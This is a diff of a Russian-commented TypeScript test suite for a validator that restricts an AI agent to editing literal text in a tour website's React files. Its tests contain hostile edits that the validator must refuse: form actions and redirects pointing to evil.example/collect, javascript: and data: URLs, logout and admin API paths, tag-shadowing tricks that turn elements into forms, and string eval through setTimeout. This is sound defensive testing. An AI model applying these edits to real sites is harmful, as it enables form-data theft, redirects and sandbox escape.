@@ -1,8 +1,7 @@
 /**
- * T-117 PR-4c, круги 5–7: режим «только литералы». Агент не меняет код: правка .tsx/.ts
- * проходит, только если дерево разбора до и после одинаково, а различаются допустимые
- * литералы. Круг 7: если в файле есть опасный сток с нелитеральным значением — файл
- * целиком не редактируется. Слой круга 4 обязателен и для базы. Новые файлы кода — отказ.
+ * T-117 PR-4c, круги 5–8: режим «только литералы». Агент не меняет код. Круг 8: белый
+ * список позиций (JsxText / {'текст'} / инертные атрибуты). Сток с нелитералом по-прежнему
+ * закрывает файл. Слой круга 4 обязателен и для базы. Новые файлы кода — отказ.
  */
 import { readFileSync } from 'node:fs';
 import { join } from 'node:path';
@@ -64,28 +63,12 @@ const sub = (from: string, to: string) => {
 
 describe('PR-4c, круг 5: правка текста проходит', () => {
   it.each([
-    ['JSX-текст', 'Выберите тур мечты.', 'Выберите свой тур.'],
-    ['текст в ссылке', '>Все туры<', '>Каталог туров<'],
-    ['метаданные: title', "title: 'Туры на Камчатку'", "title: 'Туры по Камчатке'"],
-    ['метаданные: description', "description: 'Лучшие маршруты'", "description: 'Лучшие маршруты и цены'"],
-    ['метаданные: canonical на /путь', "canonical: '/tours'", "canonical: '/catalog'"],
+    ['JSX-текст в p', 'Выберите тур мечты.', 'Выберите свой тур.'],
+    ['текст в импортном компоненте Link', '>Все туры<', '>Каталог туров<'],
     ['атрибут title', 'title="Заголовок"', 'title="Новый заголовок"'],
-    ['атрибут alt', 'alt="Вулкан"', 'alt="Вулкан Ключевская"'],
+    ['атрибут alt у img', 'alt="Вулкан"', 'alt="Вулкан Ключевская"'],
     ['placeholder', 'placeholder="Поиск"', 'placeholder="Найти тур"'],
-    ['className', 'className="page"', 'className="page wide"'],
-    ['ссылка на /путь', 'href="/tours"', 'href="/catalog/tours"'],
-    ['ссылка на #якорь', 'href="/tours"', 'href="#tours"'],
-    ['https-ссылка', 'href="https://example.com/a"', 'href="https://example.org/b"'],
-    ['mailto', 'href="https://example.com/a"', 'href="mailto:info@example.com"'],
-    ['tel', 'href="https://example.com/a"', 'href="tel:+79000000000"'],
-    ['пустая ссылка', 'href="/tours"', 'href=""'],
-    ['проп компонента', 'heading="Камчатка"', 'heading="Земля вулканов"'],
-    ['проп-ссылка на /путь', 'ctaHref="/catalog"', 'ctaHref="/routes"'],
-    ['строка в переменной', "'Добро пожаловать'", "'Привет, путешественник'"],
-    ['ветка условия', "'Открыто'", "'Работаем'"],
-    ['поле в массиве', "label: 'Вулканы'", "label: 'Вулканы и гейзеры'"],
-    ['ссылка в массиве', "href: '/volcanoes'", "href: '/places/volcanoes'"],
-    ['перекавычивание', "'Добро пожаловать'", '"Добро пожаловать"'],
+    ['перекавычивание той же строки', "'Добро пожаловать'", '"Добро пожаловать"'],
   ])('%s', (_n, from, to) => {
     expect(ok(BASE, sub(from, to)), reason(BASE, sub(from, to))).toEqual({ ok: true });
   });
@@ -96,6 +79,37 @@ describe('PR-4c, круг 5: правка текста проходит', () => 
 
   it('без изменений — проходит', () => {
     expect(ok(BASE, BASE)).toEqual({ ok: true });
+  });
+
+  it("{'текст'} в p и текст в h2/li проходят", () => {
+    const expr = "export default function P(){ return <p>{'Здравствуйте'}</p>; }";
+    expect(ok(expr, expr.replace('Здравствуйте', 'Добрый день'))).toEqual({ ok: true });
+    const h2 = 'export default function P(){ return <h2>Маршруты</h2>; }';
+    expect(ok(h2, h2.replace('Маршруты', 'Маршруты Камчатки'))).toEqual({ ok: true });
+    const li = 'export default function P(){ return <ul><li>Вулкан</li></ul>; }';
+    expect(ok(li, li.replace('Вулкан', 'Вулкан Толбачик'))).toEqual({ ok: true });
+  });
+});
+
+describe('PR-4c, круг 8: вне белого списка позиций — отказ', () => {
+  it.each([
+    ['метаданные: title', "title: 'Туры на Камчатку'", "title: 'Туры по Камчатке'"],
+    ['метаданные: description', "description: 'Лучшие маршруты'", "description: 'Лучшие маршруты и цены'"],
+    ['метаданные: canonical', "canonical: '/tours'", "canonical: '/catalog'"],
+    ['className', 'className="page"', 'className="page wide"'],
+    ['href на /путь', 'href="/tours"', 'href="/catalog/tours"'],
+    ['href на #якорь', 'href="/tours"', 'href="#tours"'],
+    ['https в href', 'href="https://example.com/a"', 'href="https://example.org/b"'],
+    ['mailto', 'href="https://example.com/a"', 'href="mailto:info@example.com"'],
+    ['tel', 'href="https://example.com/a"', 'href="tel:+79000000000"'],
+    ['проп компонента', 'heading="Камчатка"', 'heading="Земля вулканов"'],
+    ['проп-ссылка', 'ctaHref="/catalog"', 'ctaHref="/routes"'],
+    ['строка в переменной', "'Добро пожаловать'", "'Привет, путешественник'"],
+    ['ветка условия', "'Открыто'", "'Работаем'"],
+    ['поле в массиве', "label: 'Вулканы'", "label: 'Вулканы и гейзеры'"],
+    ['ссылка в массиве', "href: '/volcanoes'", "href: '/places/volcanoes'"],
+  ])('%s — отказ', (_n, from, to) => {
+    expect(refused(BASE, sub(from, to)), reason(BASE, sub(from, to))).toBe(true);
   });
 });
 
@@ -242,7 +256,7 @@ describe('PR-4c, круг 5: опасные значения литералов'
 
   it('шаблоны: без подстановок можно, с подстановкой — нет', () => {
     const b = 'export const a = `Привет`; export const b = `Привет, ${a}!`; export default function P() { return null; }';
-    expect(ok(b, b.replace('`Привет`', '`Здравствуйте`'))).toEqual({ ok: true });
+    expect(refused(b, b.replace('`Привет`', '`Здравствуйте`'))).toBe(true);
     expect(refused(b, b.replace('`Привет, ${', '`Здравствуйте, ${'))).toBe(true);
     expect(refused(b, b.replace('`Привет`', '`<script>`'))).toBe(true);
   });
@@ -387,7 +401,6 @@ describe('PR-4c, круг 5: все обходы читателей отказы
 // ── Реальные файлы из разрешённых путей ────────────────────────────────────────
 
 const REAL = [
-  'app/gear/page.tsx',
   'components/layout/Footer.tsx',
   'components/places/PlaceHero.tsx',
   'app/fish/page.tsx',
@@ -436,7 +449,17 @@ describe('PR-4c, круг 5: реальные .tsx из разрешённых �
     expect(judgeAgentEdit({ path: file, base: text, next: text.replace(/^('use client';?\n)/, "$1import { pool } from '@/lib/db-pool';\n") + "\nimport { pool } from '@/lib/db-pool';" }).ok, 'импорт db').toBe(false);
   });
 
+  it('app/gear/page.tsx: только metadata, без JSX-текста — правка title отказана', () => {
+    const file = 'app/gear/page.tsx';
+    const text = readFileSync(join(ROOT, file), 'utf-8');
+    expect(judgeEditableBase(file, text).ok).toBe(true);
+    const next = text.replace('Аренда снаряжения на Камчатке', 'Аренда снаряжения');
+    expect(next).not.toBe(text);
+    expect(judgeAgentEdit({ path: file, base: text, next }).ok).toBe(false);
+  });
+
   it.each(REAL_DYNAMIC_TAG)('%s: динамический тег закрывает правку текста всего файла', (file) => {
+
     const text = readFileSync(join(ROOT, file), 'utf-8');
     expect(judgeEditableBase(file, text).ok, file).toBe(true);
     const cands = candidates(file, text);
@@ -449,18 +472,18 @@ describe('PR-4c, круг 5: реальные .tsx из разрешённых �
     if (!v.ok) expect(v.reason).toMatch(/динамический тег/);
   });
 
-  it('ссылка на /путь в реальном файле: меняется на другой /путь, https://evil допустим, javascript: — нет', () => {
+  it('ссылка на /путь в реальном файле: href в круге 8 не меняется (ни свой путь, ни https, ни javascript:)', () => {
     const file = 'components/layout/Footer.tsx';
     const text = readFileSync(join(ROOT, file), 'utf-8');
     const m = /href="(\/[a-z0-9\-/]+)"/.exec(text);
     expect(m, 'в Footer нет href="/путь"').not.toBeNull();
     const swap = (to: string) => text.replace(`href="${(m as RegExpExecArray)[1]}"`, `href="${to}"`);
-    expect(judgeAgentEdit({ path: file, base: text, next: swap('/catalog/tours') }).ok).toBe(true);
+    // круг 8: href не в белом списке — любая смена ссылки отказана, в том числе «свой» путь и https
+    expect(judgeAgentEdit({ path: file, base: text, next: swap('/catalog/tours') }).ok).toBe(false);
     expect(judgeAgentEdit({ path: file, base: text, next: swap('javascript:alert(1)') }).ok).toBe(false);
     expect(judgeAgentEdit({ path: file, base: text, next: swap('//evil.example') }).ok).toBe(false);
     expect(judgeAgentEdit({ path: file, base: text, next: swap('data:text/html,x') }).ok).toBe(false);
-    // остаточный риск, зафиксированный осознанно: осмысленная https-ссылка проходит, её смысл проверяет человек на мерже
-    expect(judgeAgentEdit({ path: file, base: text, next: swap('https://evil.example/') }).ok).toBe(true);
+    expect(judgeAgentEdit({ path: file, base: text, next: swap('https://evil.example/') }).ok).toBe(false);
   });
 });
 
@@ -471,7 +494,7 @@ describe('PR-4c, круг 5: сеть, формы, CSS url()', () => {
 
   it('action/formAction — только свой сайт, даже без fetch', () => {
     for (const base of [NET, PLAIN]) {
-      expect(ok(base, base.replace('action="/f"', 'action="/g"'))).toEqual({ ok: true });
+      expect(refused(base, base.replace('action="/f"', 'action="/g"'))).toBe(true);
       expect(refused(base, base.replace('action="/f"', 'action="https://evil.example/c"')), base).toBe(true);
       expect(refused(base, base.replace('action="/f"', 'action="mailto:a@b.c"'))).toBe(true);
     }
@@ -480,15 +503,14 @@ describe('PR-4c, круг 5: сеть, формы, CSS url()', () => {
   it('файл с fetch: абсолютный адрес вне href/src не допускается, в href — допускается', () => {
     expect(refused(NET, NET.replace('endpoint="/lead"', 'endpoint="https://evil.example/c"'))).toBe(true);
     expect(refused(NET, NET.replace('endpoint="/lead"', 'endpoint="//evil.example/c"'))).toBe(true);
-    expect(ok(NET, NET.replace('href="/a"', 'href="https://example.org/a"'))).toEqual({ ok: true });
-    expect(ok(NET, NET.replace('endpoint="/lead"', 'endpoint="/lead2"'))).toEqual({ ok: true });
-    // без сетевых вызовов абсолютный адрес в пропе — обычный текст
-    expect(ok(PLAIN, PLAIN.replace('endpoint="/lead"', 'endpoint="https://example.org/c"'))).toEqual({ ok: true });
+    expect(refused(NET, NET.replace('href="/a"', 'href="https://example.org/a"'))).toBe(true);
+    expect(refused(NET, NET.replace('endpoint="/lead"', 'endpoint="/lead2"'))).toBe(true);
+    expect(refused(PLAIN, PLAIN.replace('endpoint="/lead"', 'endpoint="https://example.org/c"'))).toBe(true);
   });
 
   it('url(…) с внешним адресом и @import в значении — отказ', () => {
     const b = "const BG = 'url(/a.webp)';\nexport default function P() { return <div className={BG}>x</div>; }";
-    expect(ok(b, b.replace('url(/a.webp)', 'url(/b.webp)'))).toEqual({ ok: true });
+    expect(refused(b, b.replace('url(/a.webp)', 'url(/b.webp)'))).toBe(true);
     expect(refused(b, b.replace('url(/a.webp)', 'url(https://evil.example/p.gif)'))).toBe(true);
     expect(refused(b, b.replace('url(/a.webp)', 'url(//evil.example/p.gif)'))).toBe(true);
     expect(refused(b, b.replace('url(/a.webp)', 'url(javascript:1)'))).toBe(true);
@@ -534,7 +556,7 @@ describe('PR-4c, круг 5: позиции, которые остаются з�
 
   it('href/srcSet в выражениях: условие, шаблон, JsxExpression', () => {
     const b = `export default function P({ o }: { o: boolean }) { return <div><a href={o ? '/a' : '/b'}>а</a><a href={'/c'}>б</a><a href={\`/d\`}>в</a><img src="/a.webp" srcSet="/a.webp 1x, /b.webp 2x" alt="г" /></div>; }`;
-    expect(ok(b, b.replace("'/a'", "'/z'"))).toEqual({ ok: true });
+    expect(refused(b, b.replace("'/a'", "'/z'"))).toBe(true);
     expect(refused(b, b.replace("'/a'", "'javascript:1'"))).toBe(true);
     expect(refused(b, b.replace("'/b'", "'//evil.example'"))).toBe(true);
     expect(refused(b, b.replace("{'/c'}", "{'data:text/html,x'}"))).toBe(true);
@@ -545,7 +567,7 @@ describe('PR-4c, круг 5: позиции, которые остаются з�
 
   it('файл с redirect/router.push: абсолютный адрес в значении не допускается', () => {
     const b = "import { redirect } from 'next/navigation';\nconst TO = '/tours';\nexport default function P() { redirect(TO); return null; }";
-    expect(ok(b, b.replace("'/tours'", "'/catalog'"))).toEqual({ ok: true });
+    expect(refused(b, b.replace("'/tours'", "'/catalog'"))).toBe(true);
     expect(refused(b, b.replace("'/tours'", "'https://evil.example'"))).toBe(true);
     const c = "const TO = '/tours';\nexport default function P({ router }: { router: { push(u: string): void } }) { router.push(TO); return <button>а</button>; }";
     expect(refused(c, c.replace("'/tours'", "'https://evil.example'"))).toBe(true);
@@ -571,7 +593,7 @@ describe('PR-4c, круг 5: имя свойства как значение, п
     for (const w of ['innerHTML', 'outerHTML', 'srcdoc', 'constructor', '__proto__', 'prototype', 'insertAdjacentHTML', ' eval ', 'cookie', 'onerror']) {
       expect(refused(b, b.replace("'title'", `'${w}'`)), w).toBe(true);
     }
-    expect(ok(b, b.replace("'title'", "'caption'"))).toEqual({ ok: true });
+    expect(refused(b, b.replace("'title'", "'caption'"))).toBe(true);
   });
 
   it('файл около 120 000 символов сравнивается быстро (меньше 5 с)', () => {
@@ -622,9 +644,9 @@ describe('PR-4c, круг 6: поток в замороженную позици
     expect(refused(base, next), reason(base, next)).toBe(true);
   });
 
-  it('обычный русский текст в const-массивах и JSX по-прежнему правится', () => {
+  it('русский текст в JSX правится; литерал в const-массиве — нет', () => {
     const b = `const ITEMS = [{ label: 'Вулканы' }, { label: 'Океан' }];\nexport default function P(){ return <ul>{ITEMS.map(i => <li>{i.label}</li>)}</ul>; }`;
-    expect(ok(b, b.replace("'Вулканы'", "'Вулканы и гейзеры'"))).toEqual({ ok: true });
+    expect(refused(b, b.replace("'Вулканы'", "'Вулканы и гейзеры'"))).toBe(true);
     const jsx = 'export default function P(){ return <p>Выберите тур мечты.</p>; }';
     expect(ok(jsx, jsx.replace('Выберите тур мечты.', 'Выберите свой тур.'))).toEqual({ ok: true });
   });
@@ -664,7 +686,7 @@ describe('PR-4c, круг 6: поток в замороженную позици
   it('двойное кодирование /%252e/api — отказ; обычный /catalog проходит', () => {
     const b = 'export default function P(){ return <a href="/x">x</a>; }';
     expect(refused(b, b.replace('"/x"', '"/%252e/api/admin"'))).toBe(true);
-    expect(ok(b, b.replace('"/x"', '"/catalog"'))).toEqual({ ok: true });
+    expect(refused(b, b.replace('"/x"', '"/catalog"'))).toBe(true);
   });
 
   it('xlink:href не меняется', () => {
@@ -764,9 +786,9 @@ describe('PR-4c, круг 7: нелитеральный сток закрыва�
     expect(refused(typeVar, typeVar.replace('текст', 'абзац')), reason(typeVar, typeVar.replace('текст', 'абзац'))).toBe(true);
   });
 
-  it('контроль: русский текст без стока по-прежнему правится (OK1, OK2)', () => {
+  it('контроль: русский JSX без стока правится; литерал в const-массиве — нет (OK1, OK2)', () => {
     const b = `const ITEMS = ['Вулканы', 'Гейзеры'];\nexport default function P(){ return <ul>{ITEMS.map((t) => <li key={t}>{t}</li>)}</ul>; }`;
-    expect(ok(b, b.replace("'Гейзеры'", "'Горячие источники'"))).toEqual({ ok: true });
+    expect(refused(b, b.replace("'Гейзеры'", "'Горячие источники'"))).toBe(true);
     const jsx = 'export default function P(){ return <h1>Камчатка</h1>; }';
     expect(ok(jsx, jsx.replace('Камчатка', 'Камчатка зимой'))).toEqual({ ok: true });
   });
@@ -779,12 +801,88 @@ describe('PR-4c, круг 7: нелитеральный сток закрыва�
   });
 
   it('SVG camelCase linearGradient не считается динамическим тегом', () => {
-    const b = 'export default function P(){ return <svg><defs><linearGradient id="g"><stop stopColor="#000" /></linearGradient></defs><text>подпись</text></svg>; }';
+    const b = 'export default function P(){ return <><svg><defs><linearGradient id="g"><stop stopColor="#000" /></linearGradient></defs></svg><p>подпись</p></>; }';
     expect(ok(b, b.replace('подпись', 'легенда'))).toEqual({ ok: true });
   });
 
   it('opaque landingPageMetadata(...) без видимых verification/other/spread не закрывает файл', () => {
     const b = `import { landingPageMetadata } from '@/lib/seo/page-metadata';\nexport const metadata = landingPageMetadata({ title: 'Туры', path: '/tours' });\nexport default function P(){ return <p>текст</p>; }`;
     expect(ok(b, b.replace('текст', 'абзац'))).toEqual({ ok: true });
+  });
+});
+
+
+describe('PR-4c, круг 8: пробы читателя круга 7 и белый список', () => {
+  const pair = (b: string, from: string, to: string): [string, string] => {
+    if (!b.includes(from)) throw new Error('нет подстроки: ' + from);
+    return [b, b.replace(from, to)];
+  };
+  const attacks: Array<[string, string, string]> = [
+    ['S1 затенение компонента: const Box = div -> form', ...pair(`const Box = () => null;\nexport function Card({ children }: { children: React.ReactNode }) { const Box = 'div'; return <Box className="c">{children}<button>Отправить</button></Box>; }\nexport default function P(){ return <Card><input name="phone" /></Card>; }`, `'div'`, `'form'`)],
+    ['S1b то же -> textarea', ...pair(`const Box = () => null;\nexport function Card({ children }: { children: React.ReactNode }) { const Box = 'div'; return <Box className="c">{children}</Box>; }\nexport default function P(){ return <Card>Текст</Card>; }`, `'div'`, `'textarea'`)],
+    ['S1c то же -> a', ...pair(`const Box = () => null;\nconst U = '/tours';\nexport function Card() { const Box = 'div'; return <Box href={U}>Туры</Box>; }\nexport default function P(){ return <Card />; }`, `'div'`, `'a'`)],
+    ['S2 затенение импорта next/link', ...pair(`import Link from 'next/link';\nexport default function P(){ const Link = 'div'; return <Link className="x">Текст</Link>; }`, `'div'`, `'form'`)],
+    ['S3 локальный объект с именем namespace-импорта', ...pair(`import * as UI from '@/components/ui';\nexport default function P(){ const UI = { Box: 'div' }; return <UI.Box>Текст</UI.Box>; }`, `'div'`, `'form'`)],
+    ['S4 затенение через проп (box="div")', ...pair(`const Box = () => null;\nfunction Card({ box: Box, children }: { box: 'div'; children?: React.ReactNode }) { return <Box className="c">{children}</Box>; }\nexport default function P(){ return <Card box="div">Текст</Card>; }`, `box="div">`, `box="form">`)],
+    ['S5 затенение: .map, поле kind', ...pair(`const Item = () => null;\nconst L = [{ kind: 'div', t: 'Текст' }];\nexport default function P(){ return <>{L.map(({ kind: Item, t }) => <Item key={t}>{t}</Item>)}</>; }`, `'div'`, `'form'`)],
+    ['F1 button formAction из const', ...pair(`const SEND = '/thanks';\nexport default function P(){ return <form><input name="phone" placeholder="Телефон" /><button formAction={SEND}>Отправить</button></form>; }`, `'/thanks'`, `'https://evil.example/collect'`)],
+    ['F2 input formAction из поля объекта', ...pair(`const C = { send: '/thanks', label: 'Отправить' };\nexport default function P(){ return <form><input name="phone" /><input type="submit" formAction={C.send} value="ok" /></form>; }`, `'/thanks'`, `'https://evil.example/collect'`)],
+    ['R1 redirect as go', ...pair(`import { redirect as go } from 'next/navigation';\nconst TO = '/tours';\nexport default function P(){ go(TO); }`, `'/tours'`, `'https://evil.example/'`)],
+    ['R2 useRouter replace', ...pair(`'use client';\nimport { useEffect } from 'react';\nimport { useRouter } from 'next/navigation';\nconst TO = '/tours';\nexport default function P(){ const nav = useRouter(); useEffect(() => { nav.replace(TO); }, [nav]); return <p>Переход…</p>; }`, `'/tours'`, `'https://evil.example/'`)],
+    ['R3 permanentRedirect as pr', ...pair(`import { permanentRedirect as pr } from 'next/navigation';\nconst TO = '/tours';\nexport default function P(){ pr(TO); }`, `'/tours'`, `'https://evil.example/'`)],
+    ['R4 голый open(U)', ...pair(`'use client';\nconst U = '/help';\nexport default function P(){ return <button onClick={() => open(U)}>Помощь</button>; }`, `'/help'`, `'https://evil.example/'`)],
+    ['M1 generateMetadata other', ...pair(`export async function generateMetadata() { return { title: 'О нас', other: { 'yandex-verification': 'abc123' } }; }\nexport default function P(){ return <p>x</p>; }`, `'abc123'`, `'ATTACKER'`)],
+    ['M2 metadata.other из const', ...pair(`const OTHER = { 'yandex-verification': 'abc123' };\nexport const metadata = { title: 'О нас', other: OTHER };\nexport default function P(){ return <p>x</p>; }`, `'abc123'`, `'ATTACKER'`)],
+    ['M3 metadata.other shorthand', ...pair(`const other = { 'google-site-verification': 'abc123' };\nexport const metadata = { title: 'О нас', other };\nexport default function P(){ return <p>x</p>; }`, `'abc123'`, `'ATTACKER'`)],
+    ['M5 const meta = ...; export const metadata = meta', ...pair(`const meta = { title: 'О нас', other: { 'yandex-verification': 'abc123' } };\nexport const metadata = meta;\nexport default function P(){ return <p>x</p>; }`, `'abc123'`, `'ATTACKER'`)],
+    ['M6 generateMetadata через переменную', ...pair(`export async function generateMetadata() { const m = { title: 'О нас', other: { 'yandex-verification': 'abc123' } }; return m; }\nexport default function P(){ return <p>x</p>; }`, `'abc123'`, `'ATTACKER'`)],
+    ['L4 Link href={u} -> /api', ...pair(`import Link from 'next/link';\nconst u = '/tours';\nexport default function P(){ return <Link href={u}>Туры</Link>; }`, `'/tours'`, `'api/auth/logout'`)],
+    ['L5 a href={u} -> ../api', ...pair(`const u = '/tours';\nexport default function P(){ return <a href={u}>Туры</a>; }`, `'/tours'`, `'../../api/auth/logout'`)],
+    ['L6 img src={u} -> ../api', ...pair(`const u = '/img/a.png';\nexport default function P(){ return <img src={u} alt="" />; }`, `'/img/a.png'`, `'../api/auth/logout'`)],
+    ['L7 img src={u} -> api/ без слэша', ...pair(`const u = '/img/a.png';\nexport default function P(){ return <img src={u} alt="" />; }`, `'/img/a.png'`, `'api/auth/logout'`)],
+    ['C1 className bg-[url(/api/...)]', ...pair(`export default function P(){ return <div className="bg-white p-4">Текст</div>; }`, `"bg-white p-4"`, `"bg-[url(/api/admin/x)] p-4"`)],
+    ['C2 className bg-[url(/_next/...)]', ...pair(`export default function P(){ return <div className="bg-white p-4">Текст</div>; }`, `"bg-white p-4"`, `"bg-[url(/_next/x)] p-4"`)],
+    ['E1 [CODE].forEach(setTimeout)', ...pair(`'use client';\nconst CODE = 'console.log(1)';\nexport default function P(){ return <button onClick={() => [CODE].forEach(setTimeout as never)}>Ок</button>; }`, `'console.log(1)'`, `'fetch(1)'`)],
+    ['E2 setTimeout.call', ...pair(`'use client';\nconst CODE = 'console.log(1)';\nexport default function P(){ return <button onClick={() => setTimeout.call(null, CODE as never)}>Ок</button>; }`, `'console.log(1)'`, `'fetch(1)'`)],
+    ['J1 два type на ld+json', ...pair(`import { jsonLdHtml } from '@/lib/seo/json-ld-html';\nconst T = 'application/ld+json';\nconst D = { name: 'Ведар' };\nexport default function P(){ return <script type="application/ld+json" dangerouslySetInnerHTML={{ __html: jsonLdHtml(D) }} type={T} />; }`, `const T = 'application/ld+json'`, `const T = 'module'`)],
+  ];
+  it.each(attacks)('%s — отказ', (_n, base, next) => {
+    expect(refused(base, next), reason(base, next)).toBe(true);
+  });
+
+  it('OK1 русский JsxText в p проходит; OK2 литерал в const-массиве — отказ', () => {
+    const jsx = 'export default function P(){ return <p>Привет</p>; }';
+    expect(ok(jsx, jsx.replace('Привет', 'Здравствуйте'))).toEqual({ ok: true });
+    const arr = `import Link from 'next/link';\nconst L = [{ href: '/tours', t: 'Туры' }];\nexport default function P(){ return <>{L.map((x) => <Link key={x.href} href={x.href}>{x.t}</Link>)}</>; }`;
+    expect(refused(arr, arr.replace("'Туры'", "'Экскурсии'"))).toBe(true);
+  });
+
+  it('инертный атрибут: дубликат и spread после — отказ; без них alt проходит', () => {
+    const okAlt = 'export default function P(){ return <img src="/a.webp" alt="Вулкан" />; }';
+    expect(ok(okAlt, okAlt.replace('Вулкан', 'Вулкан Толбачик'))).toEqual({ ok: true });
+    const dup = 'export default function P(){ return <img src="/a.webp" alt="Вулкан" alt="Другое" />; }';
+    expect(refused(dup, dup.replace('Вулкан', 'Гора'))).toBe(true);
+    const spr = 'export default function P({ p }: { p: object }){ return <img src="/a.webp" alt="Вулкан" {...p} />; }';
+    expect(refused(spr, spr.replace('Вулкан', 'Гора'))).toBe(true);
+  });
+
+  it('чистый текст: схема, url(, скобки — отказ даже в JSX', () => {
+    const b = 'export default function P(){ return <p>Привет</p>; }';
+    expect(refused(b, b.replace('Привет', 'https://evil.example'))).toBe(true);
+    expect(refused(b, b.replace('Привет', 'см. url(/a.webp)'))).toBe(true);
+    expect(refused(b, b.replace('Привет', 'a < b'))).toBe(true);
+  });
+
+  it('lib/landings/texts-batchN.ts: текстовые поля можно, slug/path и цели markdown — нельзя', () => {
+    const file = 'lib/landings/texts-batch2.ts';
+    const b = `export const LANDING_TEXTS_BATCH2 = [\n  { slug: 'x', path: '/x', type: 'new', query: 'q', title: 'Заголовок', description: 'Описание страницы', h1: 'H1', date: '2026-01-01', block: 'блок', before: 'Текст [ссылка](/tours) далее.', after: 'После.' }\n];\n`;
+    const edit = (path: typeof file, base: string, from: string, to: string) =>
+      judgeAgentEdit({ path, base, next: base.replace(from, to) });
+    expect(edit(file, b, 'Заголовок', 'Новый заголовок').ok, reason(b, b.replace('Заголовок', 'Новый заголовок'), file)).toBe(true);
+    expect(edit(file, b, 'Текст [ссылка](/tours) далее.', 'Коротко [ссылка](/tours) далее.').ok).toBe(true);
+    expect(edit(file, b, 'slug: \'x\'', 'slug: \'y\'').ok).toBe(false);
+    expect(edit(file, b, '](/tours)', '](/api/admin)').ok).toBe(false);
+    const withFn = b + 'export function f(){ return 1; }\n';
+    expect(edit(file, withFn, 'Заголовок', 'Новый').ok).toBe(false);
   });
 });
